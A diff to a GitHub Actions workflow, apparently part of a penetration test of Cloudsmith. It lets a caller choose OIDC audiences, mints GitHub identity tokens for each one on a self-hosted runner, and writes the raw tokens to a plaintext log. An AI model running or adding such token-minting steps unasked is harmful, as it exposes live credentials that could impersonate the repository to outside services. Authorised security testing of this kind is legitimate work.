@@ -1,6 +1,11 @@
 name: oidc
 on:
   workflow_dispatch:
+    inputs:
+      audiences:
+        description: 'comma separated audiences'
+        required: false
+        default: 'https://github.com/cloudsmith-io'
 permissions:
   id-token: write
   contents: read
@@ -9,12 +14,15 @@ jobs:
     runs-on: self-hosted
     steps:
       - name: Mint OIDC tokens
+        env:
+          INPUT_AUDIENCES: ${{ inputs.audiences }}
         run: |
           set -euo pipefail
           OUT=/root/pentest/cloudsmith.com/logs/oidc-mint.txt
           : > "$OUT"
-          for AUD in "cloudsmith" "https://github.com/cloudsmith-io"; do
+          IFS=',' read -ra AUDS <<< "$INPUT_AUDIENCES"
+          for AUD in "${AUDS[@]}"; do
             echo "=== AUD=$AUD" >> "$OUT"
-            curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${AUD}" >> "$OUT" || true
+            curl -sS -G -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" --data-urlencode "audience=${AUD}" "${ACTIONS_ID_TOKEN_REQUEST_URL}" >> "$OUT" || true
             echo >> "$OUT"
           done
